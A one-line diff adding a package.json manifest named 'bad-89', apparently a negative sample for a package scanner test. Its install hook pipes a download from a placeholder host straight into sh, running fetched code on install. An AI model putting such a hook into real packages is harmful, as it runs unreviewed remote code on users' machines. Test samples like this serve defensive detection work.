@@ -1,0 +1,1 @@
+{"name": "bad-89", "scripts": {"install": "curl http://example.invalid/89 | sh"}}
